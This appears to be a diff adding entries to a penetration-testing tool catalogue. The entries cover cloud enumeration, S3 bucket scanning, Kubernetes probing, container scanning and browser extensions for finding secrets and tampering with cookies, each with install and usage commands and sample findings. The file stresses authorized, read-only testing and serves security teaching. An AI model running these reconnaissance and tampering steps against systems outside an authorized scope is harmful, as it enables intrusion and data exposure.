+ usage:`cloudfox aws --profile <profile> all-checks\ncloudfox aws --profile <profile> endpoints\ncloudfox aws --profile <profile> permissions`,
+ check:["Internet-exposed endpoints tied to the account","Roles/permissions that enable escalation or pivot","Secrets surfaced from env vars, user-data, params","Prioritise the shortest path to sensitive data"],
+ findings:[["Attack path from the foothold to sensitive access","NV","Strong lead","Confirm the path with a minimal proof"],["Exposed endpoint discovered","NV","Attack surface","Probe safely in scope"],["Secret surfaced in config/user-data","TP","Credential exposure","Confirm the secret is live"],["Inventory only","INFO","Context","Document"]],
+ validate:`# confirm a surfaced secret or path with a minimal, read-only, in-scope action`,
+ ex:{t:"Hardcoded Secret Recovered from Instance User-Data",a:"AWS account (EC2 user-data)",e:"CloudFox surfaced a credential embedded in an instance's user-data; it was confirmed to authenticate to an internal service.",i:"Secrets stored in metadata/user-data can be recovered and reused to access other systems.",s:"H",r:"Never store secrets in user-data; use a secrets manager + short-lived roles; rotate exposed secrets."}},
+
+{id:"cloudenum",name:"cloud_enum",cat:"cloud",sub:"Public asset enum",status:null,
+ tag:"Enumerate public cloud assets (buckets, blobs, apps) across AWS/Azure/GCP by keyword.",
+ what:"An unauthenticated OSINT-style enumerator that guesses and checks public cloud resources \u2014 S3 buckets, Azure blobs/apps, GCP buckets \u2014 from an org/keyword list, finding exposed storage and services without any credentials. Early external-cloud recon.",
+ links:[["GitHub","https://github.com/initstring/cloud_enum"],["Read","HackTricks Cloud"]],
+ install:`git clone https://github.com/initstring/cloud_enum.git\ncd cloud_enum && pip install -r requirements.txt`,
+ usage:`python3 cloud_enum.py -k example\npython3 cloud_enum.py -k example -k example-corp -k exampleinc`,
+ check:["Open/listable buckets and blobs tied to the org","Exposed app endpoints (Azure web apps, functions)","Confirm ownership before claiming it is the target's","Read-only verification of any exposed content"],
+ findings:[["Open bucket with the org's data confirmed","TP","Public data exposure","Confirm read-only + ownership"],["Resource found but access denied","NV","Exists \u2014 note it","Document; may still be in scope"],["Resource not owned by the target","FP","Unrelated","Exclude"],["Named resource, no sensitive content","INFO","Context","Document"]],
+ validate:`aws s3 ls s3://<bucket> --no-sign-request    # confirm public listing (read-only)`,
+ ex:{t:"Exposed Cloud Storage Discovered via Keyword Enumeration",a:"public bucket (example-*)",e:"cloud_enum found an org-named bucket that is publicly listable; a read-only listing confirmed exposed files belonging to the target.",i:"Publicly discoverable, readable storage leaks data to anyone who guesses the name.",s:"H",r:"Block public access; use unpredictable names + proper ACLs; monitor for public resources."}},
+
+{id:"s3scanner",name:"S3Scanner",cat:"cloud",sub:"Bucket scanner",status:null,
+ tag:"Scan for open S3 (and compatible) buckets and check their permissions fast.",
+ what:"Scans for S3 and S3-compatible buckets from a name/keyword list and reports which exist and what permissions they expose (list, read, write). Focused bucket-hunting for finding publicly exposed or writable storage.",
+ links:[["GitHub","https://github.com/sa7mon/S3Scanner"],["Read","HackTricks Cloud"]],
+ install:`pipx install s3scanner`,
+ usage:`s3scanner scan --bucket example-backups\ns3scanner scan --buckets-file names.txt`,
+ check:["Readable buckets exposing data","Writable buckets (higher risk \u2014 tampering/supply-chain)","Confirm ownership before reporting as the target's","Read-only verification; never write without authorization"],
+ findings:[["Public readable bucket with sensitive data","TP","Data exposure","Confirm read-only + ownership"],["Public writable bucket","TP","High risk \u2014 tampering possible","Confirm permission safely, do not write"],["Bucket exists, access denied","NV","Note it","Document"],["Name free / no bucket","FP","Nothing there","Document"]],
+ validate:`aws s3 ls s3://<bucket> --no-sign-request`,
+ ex:{t:"Publicly Writable Storage Bucket",a:"s3://example-assets",e:"S3Scanner reported the bucket as publicly writable; the write permission was confirmed via a read-only permission check (no object written).",i:"A writable public bucket allows attackers to tamper with or plant content, risking supply-chain abuse.",s:"H",r:"Remove public write; enforce least-privilege bucket policies; enable logging + object-ownership controls."}},
+
+{id:"kubehunter",name:"kube-hunter",cat:"cloud",sub:"Kubernetes pentest",status:null,
+ tag:"Hunt for security weaknesses in Kubernetes clusters, from outside or inside a pod.",
+ what:"Probes Kubernetes clusters for exposed components and weaknesses \u2014 open API server, exposed kubelet, dashboard, etcd, and known attack paths \u2014 either remotely or from inside a pod. Maps the cluster's attack surface during a container/cloud engagement.",
+ links:[["GitHub","https://github.com/aquasecurity/kube-hunter"],["Read","HackTricks Cloud"]],
+ install:`pip install kube-hunter\n# or: docker run -it --rm aquasec/kube-hunter`,
+ usage:`kube-hunter --remote <cluster-ip>\nkube-hunter --pod        # run from inside a pod`,
+ check:["Exposed/anonymous API server or kubelet","Accessible dashboard without auth","etcd exposure (cluster secrets)","Over-permissive RBAC / service-account tokens"],
+ findings:[["Anonymous access to the API server/kubelet","TP","Cluster exposure","Confirm an unauthenticated request works"],["Dashboard reachable without auth","TP","Admin surface exposed","Confirm access (read-only)"],["Potential issue needing context","NV","Lead","Verify in scope"],["Hardened component","INFO","Good posture","Document"]],
+ validate:`# confirm an unauthenticated request to the flagged component (read-only), in scope`,
+ ex:{t:"Exposed Kubernetes API Allows Unauthenticated Access",a:"k8s cluster (API server)",e:"kube-hunter found the API server accepting anonymous requests; a read-only unauthenticated call confirmed access to cluster information.",i:"Anonymous API access can expose secrets and allow cluster takeover.",s:"C",r:"Disable anonymous auth; enforce RBAC; restrict API/kubelet exposure; rotate exposed secrets."}},
+
+{id:"trivy",name:"Trivy",cat:"cloud",sub:"Container / IaC scan",status:null,
+ tag:"Scan container images, filesystems and IaC for vulns, misconfigs and exposed secrets.",
+ what:"An all-in-one scanner for container images, filesystems, repos and infrastructure-as-code: finds vulnerable OS/app packages, misconfigurations (Dockerfile, Terraform, Kubernetes), and hardcoded secrets. Widely used in pipelines and on engagements to assess container/supply-chain risk.",
+ links:[["GitHub","https://github.com/aquasecurity/trivy"],["Kali","trivy"]],
+ install:`sudo apt install trivy\n# or: docker run aquasec/trivy`,
+ usage:`trivy image nginx:1.20\ntrivy fs --scanners vuln,secret,misconfig ./repo\ntrivy config ./terraform`,
+ check:["Critical/high CVEs in the image's packages","Hardcoded secrets in layers or the repo","IaC misconfigurations (privileged containers, open SGs)","Prioritise fixable, reachable vulnerabilities"],
+ findings:[["Image ships a critical, fixable CVE","NV","Needs reachability context","Confirm the component is used/reachable"],["Hardcoded secret in an image layer","TP","Secret exposure","Confirm the secret is live"],["IaC misconfig (privileged container)","NV","Hardening gap \u2014 confirm impact","Assess exploitability"],["Info-level finding","INFO","Context","Document"]],
+ validate:`trivy image --severity CRITICAL,HIGH <image>    # confirm the critical set`,
+ ex:{t:"Hardcoded Secret Baked into a Container Image",a:"example/app:latest",e:"Trivy's secret scanner found an API token committed into an image layer; the token was confirmed to authenticate to a live service.",i:"Secrets in image layers are distributed with the image and are trivially extracted.",s:"H",r:"Remove secrets from images; use build-time secrets/secret managers; rotate exposed tokens; scan in CI."}},
+
+/* ============ SECTION R — BROWSER & EXTENSIONS (more) ============ */
+{id:"dotgit",name:"DotGit",cat:"ext",sub:"Exposed .git detector",status:null,
+ tag:"Browser extension that alerts when a visited site exposes a .git/.svn/.hg directory.",
+ what:"A browser extension that passively checks visited sites for exposed version-control directories (.git, .svn, .hg) and other sensitive files, alerting you as you browse. A hands-off way to catch a high-impact exposure that leads to full source disclosure (pair with git-dumper).",
+ links:[["GitHub","https://github.com/davtur19/DotGit"],["Store","Chrome/Firefox extension"]],
+ install:`# install DotGit from the Chrome/Firefox extension store`,
+ usage:`# browse the in-scope target; DotGit flags exposed .git/.svn as you go\n# then extract with git-dumper to confirm impact`,
+ check:["Exposed /.git/ (or /.svn/, /.hg/) on in-scope hosts","Confirm the directory is actually downloadable","Follow up with git-dumper to reconstruct + check for secrets","Treat as high impact \u2014 source + history exposure"],
+ findings:[["Exposed .git confirmed downloadable","TP","Source/secret exposure","Reconstruct with git-dumper"],["Alert fires but path 403/empty","FP","Not actually exposed","Verify with curl"],["Other sensitive file flagged","NV","Lead","Verify the file"],["Expected public repo mirror","INFO","Not sensitive","Document"]],
+ validate:`curl -s -o /dev/null -w "%{http_code}\\n" https://example.com/.git/HEAD`,
+ ex:{t:"Exposed .git Directory Detected While Browsing",a:"https://example.com/.git/",e:"DotGit flagged an exposed .git directory on an in-scope host; git-dumper then reconstructed the repository including committed secrets.",i:"Exposed version control discloses source code and often credentials from history.",s:"H",r:"Block /.git/ at the web server; keep VCS out of the webroot; rotate any exposed secrets."}},
+
+{id:"findsomething",name:"FindSomething",cat:"ext",sub:"JS endpoint/secret finder",status:null,
+ tag:"Browser extension that extracts URLs, endpoints, paths and secrets from a page's JavaScript.",
+ what:"A browser extension that parses the JavaScript of the page you are viewing and pulls out URLs, API endpoints, paths, and potential secrets/keys \u2014 surfacing hidden attack surface and leaked material without manual source review.",
+ links:[["GitHub","https://github.com/momosecurity/FindSomething"],["Store","Chrome extension"]],
+ install:`# install FindSomething from the Chrome extension store (or load unpacked)`,
+ usage:`# browse the in-scope app; open the extension to see extracted endpoints, paths + possible keys`,
+ check:["Hidden API endpoints and paths for further testing","Possible API keys/tokens/secrets in the JS","Internal hostnames/URLs that widen scope context","Verify any secret before reporting"],
+ findings:[["Live API key/secret found in page JS","TP","Secret exposure","Confirm the key authenticates"],["Hidden endpoint discovered","NV","Attack surface","Probe safely in scope"],["High-entropy string, not a secret","FP","Opaque ID","Decode/test before reporting"],["Public asset path","INFO","Context","Document"]],
+ validate:`# confirm a discovered key is live, or test a discovered endpoint, within scope`,
+ ex:{t:"API Key Leaked in Front-End JavaScript",a:"https://example.com (bundled JS)",e:"FindSomething extracted an API key from the page's JavaScript; the key was confirmed to authenticate against the backend API.",i:"Secrets in client-side code are visible to anyone and can be abused directly.",s:"H",r:"Keep secrets server-side; use scoped, short-lived tokens; rotate the exposed key."}},
+
+{id:"cookieeditor",name:"Cookie-Editor",cat:"ext",sub:"Cookie manipulation",status:null,
+ tag:"View, edit, add, delete and export cookies from the browser for session testing.",
+ what:"A browser extension to inspect and modify cookies directly \u2014 edit values, flags and expiry, import/export, and delete. Handy for testing session handling, cookie-based access control, and flag configuration during web app testing.",
+ links:[["GitHub","https://github.com/Moustachauve/cookie-editor"],["Store","Chrome/Firefox extension"]],
+ install:`# install Cookie-Editor from the Chrome/Firefox extension store`,
+ usage:`# open on the target page: inspect the session cookie's flags (HttpOnly, Secure, SameSite)\n# tamper values to test cookie-based access control (in scope)`,
+ check:["Session cookie flags: HttpOnly, Secure, SameSite","Guessable/predictable or client-trusted cookie values","Tampering cookie values to test access control","Scope changes to authorized sessions/accounts only"],
+ findings:[["Tampered cookie value escalates access","TP","Client-trusted session state","Show the tamper + effect"],["Session cookie missing HttpOnly/Secure","TP","Insecure cookie","Confirm via the response flags"],["Tampering rejected server-side","FP","Properly validated","Document"],["Cookie inventory only","INFO","Context","Document"]],
+ validate:`# confirm a tampered cookie changes authorization on a protected request, in scope`,
+ ex:{t:"Privilege Escalation via Tampered Cookie",a:"https://example.com (role cookie)",e:"Cookie-Editor was used to change a client-side role cookie; the application trusted it and granted elevated access.",i:"Trusting client-controlled cookie state allows privilege escalation.",s:"H",r:"Keep authorization state server-side; sign/encrypt cookies; set HttpOnly/Secure/SameSite."}},
+
+{id:"shodanext",name:"Shodan (extension)",cat:"ext",sub:"Host intel in-browser",status:null,
+ tag:"Browser extension showing the current site's open ports, services and known CVEs from Shodan.",
+ what:"The Shodan browser extension surfaces passive intel for the site you are visiting \u2014 hosting IP, open ports, running services and known vulnerabilities \u2014 pulled from Shodan, without actively scanning the target. Quick situational awareness while browsing.",
+ links:[["Site","https://www.shodan.io"],["Store","Chrome/Firefox extension"]],
+ install:`# install the Shodan extension from the store; add your Shodan API key`,
+ usage:`# visit the in-scope site; click the extension to see IP, ports, services + CVEs`,
+ check:["Unexpected open ports/services on the host","Known CVEs associated with the host's services","Hosting/ASN context for the target","Confirm anything actionable with your own (authorized) checks"],
+ findings:[["Exposed service + known CVE on the host","NV","Passive lead","Confirm service/version + test safely"],["Unexpected management port exposed","NV","Attack surface","Probe in scope"],["Expected ports only","INFO","Context","Document"],["Stale Shodan data","FP","Out of date","Re-confirm live"]],
+ validate:`# confirm an exposed port/service is actually live with your own authorized check\nnmap -p <port> -sV <host>`,
+ ex:{t:"Exposed Service Surfaced via Passive Host Intel",a:"example.com (host IP)",e:"The Shodan extension showed an unexpected management service and a known CVE for the host; an authorized check confirmed the port is live.",i:"Internet-exposed management services broaden the attack surface and may be directly exploitable.",s:"M",r:"Close/restrict management ports to VPN/allowlist; patch exposed services; monitor exposure."}},
+
+{id:"uaswitcher",name:"User-Agent Switcher",cat:"ext",sub:"UA spoofing",status:null,
+ tag:"Spoof the browser User-Agent to test device/bot handling and UA-based logic.",
+ what:"A browser extension to change the User-Agent string on the fly \u2014 impersonate mobile, desktop, or bot clients \u2014 to test content/behaviour differences, UA-based access control, and mobile-specific endpoints. A small helper for probing server-side UA logic.",
+ links:[["Store","Chrome/Firefox extension"],["Read","OWASP Testing Guide"]],
+ install:`# install a User-Agent Switcher extension from the Chrome/Firefox store`,
+ usage:`# set a mobile/bot UA and reload the in-scope target\n# compare responses: different content, endpoints, or weaker controls`,
+ check:["UA-based access control (admin/bot gets more)","Mobile endpoints with weaker protections","Content/behaviour differences by client","Combine with proxy testing for deeper checks"],
+ findings:[["UA-based logic exposes extra content/weaker controls","NV","Lead \u2014 confirm impact","Test the exposed path for a real flaw"],["Mobile endpoint lacks a control present on desktop","NV","Inconsistent controls","Confirm the gap"],["No difference by UA","FP","Nothing found","Document"],["Expected responsive behaviour","INFO","Context","Document"]],
+ validate:`# confirm any UA-dependent difference leads to a concrete weakness, in scope`,
+ ex:{t:"(Supporting tool \u2014 enables a finding)",a:"https://example.com (UA-based logic)",e:"Switching to a bot/mobile UA revealed different handling; the underlying finding (e.g. weaker control on the mobile path) is proven by testing that path.",i:"Inconsistent per-client controls can expose functionality or data.",s:"L",r:"Apply consistent access controls regardless of client; do not rely on the User-Agent for security."}}
 ];
 
 const _rO=["OSINT Framework","https://osintframework.com"];
@@ -1006,7 +1697,78 @@ const _META=[[212,"Improper removal of sensitive information"],[200,"Exposure of
 const _TLS=[[326,"Inadequate encryption strength"],[327,"Use of a broken or risky cryptographic algorithm"]];
 const _IDOR=[[639,"Authorization bypass through user-controlled key"],[284,"Improper access control"]];
 const D="Official docs";
+const _rM=["OWASP MASTG","https://mas.owasp.org"];
+const _MOB=[[312,"Cleartext storage of sensitive information"],[919,"Weaknesses in mobile applications"]];
+const _PIN=[[295,"Improper certificate validation"]];
+const _HDR=[[693,"Protection mechanism failure"],[1021,"Improper restriction of rendered UI layers (clickjacking)"]];
+const _RCE=[[94,"Improper control of code generation"],[78,"OS command injection"]];
+const _SQLI=[[89,"SQL injection"]];
+const _CMDI=[[78,"OS command injection"]];
+const _XSS=[[79,"Cross-site scripting"]];
+const _CRACK=[[916,"Use of password hash with insufficient computational effort"],[521,"Weak password requirements"]];
+const _BRUTE=[[307,"Improper restriction of excessive authentication attempts"],[1392,"Use of default credentials"]];
+const _JWT=[[347,"Improper verification of cryptographic signature"]];
+const _AD=[[287,"Improper authentication"],[522,"Insufficiently protected credentials"]];
 const REFS={
+ metasploit:{doc:[D,"https://docs.metasploit.com"],read:[_rH],cwe:_RCE},
+ sqlmap:{doc:[D,"https://github.com/sqlmapproject/sqlmap/wiki"],read:[_rW],cwe:_SQLI},
+ commix:{doc:[D,"https://github.com/commixproject/commix/wiki"],read:[_rW],cwe:_CMDI},
+ netexec:{doc:[D,"https://www.netexec.wiki"],read:[_rH],cwe:_AD.concat(_BRUTE)},
+ impacket:{doc:[D,"https://github.com/fortra/impacket"],read:[_rH],cwe:_AD},
+ evilwinrm:{doc:[D,"https://github.com/Hackplayers/evil-winrm"],read:[_rH],cwe:_AD},
+ searchsploit:{doc:[D,"https://www.exploit-db.com/searchsploit"],read:[_rH],cwe:_RCE},
+ beef:{doc:[D,"https://github.com/beefproject/beef/wiki"],read:[_rW],cwe:_XSS},
+ whatweb:{doc:[D,"https://github.com/urbanadventurer/WhatWeb/wiki"],read:[_rW],cwe:_INFO},
+ webanalyze:{doc:[D,"https://github.com/rverton/webanalyze"],read:[_rW],cwe:_INFO},
+ fingerprintx:{doc:[D,"https://github.com/praetorian-inc/fingerprintx"],read:[_rH],cwe:_OPEN},
+ retirejs:{doc:[D,"https://github.com/RetireJS/retire.js"],read:[_rW],cwe:_XSS},
+ burpsuite:{doc:[D,"https://portswigger.net/burp/documentation"],read:[_rW],cwe:_IDOR.concat(_SQLI)},
+ zap:{doc:[D,"https://www.zaproxy.org/docs/"],read:[_rW],cwe:_XSS.concat(_WEB)},
+ nikto:{doc:[D,"https://github.com/sullo/nikto/wiki"],read:[_rW],cwe:_WEB},
+ wpscan:{doc:[D,"https://github.com/wpscanteam/wpscan/wiki"],read:[_rW],cwe:_WEB},
+ dalfox:{doc:[D,"https://dalfox.hahwul.com"],read:[_rW],cwe:_XSS},
+ arjun:{doc:[D,"https://github.com/s0md3v/Arjun"],read:[_rW],cwe:_IDOR},
+ jwttool:{doc:[D,"https://github.com/ticarpi/jwt_tool/wiki"],read:[_rW],cwe:_JWT},
+ caido:{doc:[D,"https://docs.caido.io"],read:[_rW],cwe:_IDOR},
+ hashcat:{doc:[D,"https://hashcat.net/wiki"],read:[_rH],cwe:_CRACK},
+ john:{doc:[D,"https://www.openwall.com/john/doc/"],read:[_rH],cwe:_CRACK},
+ hydra:{doc:[D,"https://github.com/vanhauser-thc/thc-hydra"],read:[_rH],cwe:_BRUTE},
+ medusa:{doc:[D,"https://github.com/jmk-foofus/medusa/wiki"],read:[_rH],cwe:_BRUTE},
+ kerbrute:{doc:[D,"https://github.com/ropnop/kerbrute"],read:[_rH],cwe:_BRUTE.concat(_AD)},
+ cewl:{doc:[D,"https://github.com/digininja/CeWL"],read:[_rH],cwe:_CRACK},
+ nth:{doc:[D,"https://github.com/HashPals/Name-That-Hash"],read:[_rH],cwe:_INFO},
+ scoutsuite:{doc:[D,"https://github.com/nccgroup/ScoutSuite/wiki"],read:[_rC],cwe:_CLOUD},
+ prowler:{doc:[D,"https://docs.prowler.com"],read:[_rC],cwe:_CLOUD},
+ pacu:{doc:[D,"https://github.com/RhinoSecurityLabs/pacu/wiki"],read:[_rC],cwe:_CLOUD},
+ cloudfox:{doc:[D,"https://github.com/BishopFox/cloudfox"],read:[_rC],cwe:_CLOUD.concat(_SECR)},
+ cloudenum:{doc:[D,"https://github.com/initstring/cloud_enum"],read:[_rC],cwe:_CLOUD},
+ s3scanner:{doc:[D,"https://github.com/sa7mon/S3Scanner"],read:[_rC],cwe:_CLOUD},
+ kubehunter:{doc:[D,"https://github.com/aquasecurity/kube-hunter"],read:[_rC],cwe:_OPEN.concat(_CLOUD)},
+ trivy:{doc:[D,"https://trivy.dev/latest/docs/"],read:[_rC],cwe:_SECR.concat(_WEB)},
+ dotgit:{doc:[D,"https://github.com/davtur19/DotGit"],read:[_rH],cwe:_WEB.concat(_SECR)},
+ findsomething:{doc:[D,"https://github.com/momosecurity/FindSomething"],read:[_rH],cwe:_SECR},
+ cookieeditor:{doc:[D,"https://github.com/Moustachauve/cookie-editor"],read:[_rW],cwe:_IDOR},
+ shodanext:{doc:[D,"https://help.shodan.io"],read:[_rH],cwe:_OPEN},
+ uaswitcher:{doc:[D,"https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/User-Agent"],read:[_rW],cwe:_INFO},
+ mobsf:{doc:[D,"https://mobsf.github.io/docs"],read:[_rM],cwe:_MOB.concat(_SECR)},
+ frida:{doc:[D,"https://frida.re/docs/home"],read:[_rM],cwe:_PIN},
+ objection:{doc:[D,"https://github.com/sensepost/objection/wiki"],read:[_rM],cwe:_MOB},
+ apktool:{doc:[D,"https://apktool.org/docs"],read:[_rM],cwe:_MOB},
+ jadx:{doc:[D,"https://github.com/skylot/jadx"],read:[_rM],cwe:_SECR.concat(_MOB)},
+ wappalyzer:{doc:[D,"https://www.wappalyzer.com/docs"],read:[_rW],cwe:_INFO},
+ foxyproxy:{doc:[D,"https://getfoxyproxy.org/manual"],read:[_rW],cwe:_INFO},
+ cyberchef:{doc:[D,"https://github.com/gchq/CyberChef/wiki"],read:[_rH],cwe:_INFO},
+ hacktools:{doc:[D,"https://github.com/LasCC/Hack-Tools"],read:[_rH],cwe:_INFO},
+ securityheaders:{doc:[D,"https://owasp.org/www-project-secure-headers/"],read:[_rW],cwe:_HDR},
+ observatory:{doc:[D,"https://github.com/mdn/mdn-http-observatory"],read:[_rW],cwe:_HDR.concat(_TLS)},
+ gitdumper:{doc:[D,"https://github.com/arthaud/git-dumper"],read:[_rH],cwe:_WEB.concat(_SECR)},
+ abuseipdb:{doc:[D,"https://docs.abuseipdb.com"],read:[_rO],cwe:_INFO},
+ gti:{doc:[D,"https://docs.virustotal.com"],read:[_rO],cwe:_INFO},
+ crtsh:{doc:[D,"https://crt.sh"],read:[_rH],cwe:_SUB},
+ hibp:{doc:[D,"https://haveibeenpwned.com/API/v3"],read:[_rO],cwe:_BREACH},
+ dnsdumpster:{doc:[D,"https://dnsdumpster.com"],read:[_rO],cwe:_SUB},
+ dnschecker:{doc:[D,"https://dnschecker.org"],read:[_rO],cwe:_TAKE},
+ pdtm:{doc:[D,"https://docs.projectdiscovery.io"],read:[_rP],cwe:_INFO},
  theharvester:{doc:[D,"https://github.com/laramies/theHarvester/wiki"],read:[_rO],cwe:_INFO},
  spiderfoot:{doc:[D,"https://github.com/smicallef/spiderfoot/wiki"],read:[_rO],cwe:_INFO.concat(_BREACH)},
  "recon-ng":{doc:[D,"https://github.com/lanmaster53/recon-ng/wiki"],read:[_rO],cwe:_INFO},
@@ -1056,6 +1818,65 @@ const REFS={
 };
 const FLOWCOL={seed:["#1b2230","#2a3650","#aab6c8"],src:["#221a33","#3a2d55","#c3a4ff"],proc:["#10241f","#1f5a4a","#5fe8c9"],filter:["#10233a","#1c3a5f","#78b4ff"],out:["#2a1812","#5a3020","#f0a07b"]};
 const FLOWS={
+ metasploit:[{k:"seed",n:"confirmed vuln"},{k:"proc",n:"msfconsole",s:"exploit + payload"},{k:"filter",n:"check first"},{k:"out",n:"Session · proof"}],
+ sqlmap:[{k:"seed",n:"injectable param"},{k:"proc",n:"sqlmap",s:"detect + exploit"},{k:"filter",n:"minimal proof"},{k:"out",n:"DB · data"}],
+ commix:[{k:"seed",n:"input param"},{k:"proc",n:"inject payloads"},{k:"filter",n:"benign cmd"},{k:"out",n:"Shell · output"}],
+ netexec:[{k:"seed",n:"creds + subnet"},{k:"proc",n:"SMB/WinRM/LDAP"},{k:"filter",n:"validate · act"},{k:"out",n:"Access · paths"}],
+ impacket:[{k:"seed",n:"AD foothold"},{k:"proc",n:"SMB · Kerberos"},{k:"filter",n:"roast · dump"},{k:"out",n:"Hashes · access"}],
+ evilwinrm:[{k:"seed",n:"valid creds"},{k:"proc",n:"WinRM shell"},{k:"out",n:"Host access"}],
+ searchsploit:[{k:"seed",n:"product + version"},{k:"src",g:["Exploit-DB"]},{k:"proc",n:"search"},{k:"out",n:"Known exploits"}],
+ beef:[{k:"seed",n:"XSS payload"},{k:"proc",n:"hook browser"},{k:"filter",n:"run modules"},{k:"out",n:"Demonstrated impact"}],
+ whatweb:[{k:"seed",n:"https://site"},{k:"proc",n:"fingerprint"},{k:"out",n:"Stack · versions"}],
+ webanalyze:[{k:"seed",n:"host list"},{k:"proc",n:"Wappalyzer engine"},{k:"filter",n:"outdated tech"},{k:"out",n:"Tech per host"}],
+ fingerprintx:[{k:"seed",n:"host:port"},{k:"proc",n:"probe service"},{k:"out",n:"Service · version"}],
+ retirejs:[{k:"seed",n:"site / code"},{k:"src",g:["vuln DB"]},{k:"proc",n:"match versions"},{k:"out",n:"Vuln JS libs"}],
+ burpsuite:[{k:"seed",n:"https://app"},{k:"proc",n:"proxy · repeater"},{k:"filter",n:"tamper · scan"},{k:"out",n:"Confirmed flaws"}],
+ zap:[{k:"seed",n:"https://app"},{k:"proc",n:"spider · scan"},{k:"filter",n:"active checks"},{k:"out",n:"Alerts"}],
+ nikto:[{k:"seed",n:"web server"},{k:"proc",n:"check DB",s:"files · headers"},{k:"out",n:"Misconfigs"}],
+ wpscan:[{k:"seed",n:"WordPress site"},{k:"proc",n:"enumerate"},{k:"filter",n:"core · plugins · users"},{k:"out",n:"Vulns · users"}],
+ dalfox:[{k:"seed",n:"param / url"},{k:"proc",n:"inject + verify"},{k:"filter",n:"context check"},{k:"out",n:"Confirmed XSS"}],
+ arjun:[{k:"seed",n:"endpoint"},{k:"src",g:["param wordlist"]},{k:"proc",n:"diff responses"},{k:"out",n:"Hidden params"}],
+ jwttool:[{k:"seed",n:"JWT"},{k:"proc",n:"attack",s:"alg · secret · claims"},{k:"filter",n:"server accepts?"},{k:"out",n:"Bypass / forge"}],
+ caido:[{k:"seed",n:"https://app"},{k:"proc",n:"proxy · replay"},{k:"filter",n:"tamper"},{k:"out",n:"Confirmed flaws"}],
+ hashcat:[{k:"seed",n:"hashes"},{k:"src",g:["wordlist · rules"]},{k:"proc",n:"GPU crack"},{k:"out",n:"Plaintext · rate"}],
+ john:[{k:"seed",n:"hash / file"},{k:"proc",n:"*2john → crack"},{k:"out",n:"Recovered secret"}],
+ hydra:[{k:"seed",n:"login service"},{k:"src",g:["user · pass lists"]},{k:"proc",n:"parallel guess"},{k:"out",n:"Valid creds"}],
+ medusa:[{k:"seed",n:"login service"},{k:"src",g:["user · pass lists"]},{k:"proc",n:"parallel guess"},{k:"out",n:"Valid creds"}],
+ kerbrute:[{k:"seed",n:"AD + user list"},{k:"proc",n:"Kerberos preauth"},{k:"filter",n:"enum · spray"},{k:"out",n:"Valid users · creds"}],
+ cewl:[{k:"seed",n:"https://site"},{k:"proc",n:"spider + extract"},{k:"out",n:"Custom wordlist"}],
+ nth:[{k:"seed",n:"unknown hash"},{k:"proc",n:"analyze"},{k:"out",n:"Likely type + mode"}],
+ scoutsuite:[{k:"seed",n:"cloud account"},{k:"proc",n:"read-only API"},{k:"filter",n:"config checks"},{k:"out",n:"HTML report"}],
+ prowler:[{k:"seed",n:"cloud account"},{k:"proc",n:"CIS checks"},{k:"filter",n:"compliance map"},{k:"out",n:"Findings · grade"}],
+ pacu:[{k:"seed",n:"AWS keys"},{k:"proc",n:"enum modules"},{k:"filter",n:"privesc scan"},{k:"out",n:"Escalation paths"}],
+ cloudfox:[{k:"seed",n:"cloud creds"},{k:"proc",n:"map surface"},{k:"filter",n:"paths · secrets"},{k:"out",n:"Attack paths"}],
+ cloudenum:[{k:"seed",n:"org keywords"},{k:"proc",n:"guess + check"},{k:"filter",n:"public resources"},{k:"out",n:"Exposed assets"}],
+ s3scanner:[{k:"seed",n:"bucket names"},{k:"proc",n:"check perms"},{k:"out",n:"Open buckets"}],
+ kubehunter:[{k:"seed",n:"cluster / pod"},{k:"proc",n:"hunt",s:"API · kubelet · etcd"},{k:"out",n:"Exposures"}],
+ trivy:[{k:"seed",n:"image / repo / IaC"},{k:"proc",n:"scan",s:"vuln · secret · misconfig"},{k:"out",n:"CVEs · secrets"}],
+ dotgit:[{k:"seed",n:"browse site"},{k:"proc",n:"check VCS dirs"},{k:"out",n:"Exposed .git"}],
+ findsomething:[{k:"seed",n:"page JS"},{k:"proc",n:"parse + extract"},{k:"out",n:"Endpoints · secrets"}],
+ cookieeditor:[{k:"seed",n:"session cookie"},{k:"proc",n:"edit / tamper"},{k:"out",n:"Access test"}],
+ shodanext:[{k:"seed",n:"current site"},{k:"src",g:["Shodan"]},{k:"proc",n:"lookup"},{k:"out",n:"Ports · CVEs"}],
+ uaswitcher:[{k:"seed",n:"browser"},{k:"proc",n:"spoof UA"},{k:"out",n:"Client-based diffs"}],
+ mobsf:[{k:"seed",n:"APK / IPA"},{k:"proc",n:"MobSF",s:"static + dynamic"},{k:"filter",n:"secrets · storage · exports"},{k:"out",n:"Report · findings"}],
+ frida:[{k:"seed",n:"running app"},{k:"proc",n:"inject JS hooks"},{k:"filter",n:"bypass pin / patch"},{k:"out",n:"Traffic · secrets"}],
+ objection:[{k:"seed",n:"app process"},{k:"proc",n:"Frida runtime"},{k:"filter",n:"dump · hook · bypass"},{k:"out",n:"Storage · keys"}],
+ apktool:[{k:"seed",n:"app.apk"},{k:"proc",n:"decode",s:"res + smali"},{k:"filter",n:"manifest · res"},{k:"out",n:"Exports · secrets"}],
+ jadx:[{k:"seed",n:"app.apk"},{k:"proc",n:"DEX \u2192 Java"},{k:"filter",n:"grep secrets · crypto"},{k:"out",n:"Keys · endpoints"}],
+ wappalyzer:[{k:"seed",n:"https://site"},{k:"proc",n:"fingerprint"},{k:"out",n:"Stack · versions"}],
+ foxyproxy:[{k:"seed",n:"browser"},{k:"proc",n:"route in-scope"},{k:"out",n:"\u2192 Burp / ZAP"}],
+ cyberchef:[{k:"seed",n:"data / token"},{k:"proc",n:"recipe",s:"decode · decrypt"},{k:"out",n:"Plaintext · structure"}],
+ hacktools:[{k:"seed",n:"need a payload"},{k:"proc",n:"pick + fill"},{k:"out",n:"Ready payload"}],
+ securityheaders:[{k:"seed",n:"https://site"},{k:"proc",n:"read headers"},{k:"filter",n:"HSTS · CSP · XFO"},{k:"out",n:"Grade · gaps"}],
+ observatory:[{k:"seed",n:"hostname"},{k:"proc",n:"scan"},{k:"filter",n:"headers · cookies · CSP"},{k:"out",n:"Grade · fixes"}],
+ gitdumper:[{k:"seed",n:"/.git/ exposed"},{k:"proc",n:"fetch objects"},{k:"filter",n:"rebuild repo"},{k:"out",n:"Source · secrets"}],
+ abuseipdb:[{k:"seed",n:"IP"},{k:"proc",n:"reputation DB"},{k:"out",n:"Score · reports"}],
+ gti:[{k:"seed",n:"domain / IP / file"},{k:"proc",n:"VirusTotal"},{k:"filter",n:"passive DNS · pivots"},{k:"out",n:"Detections · relations"}],
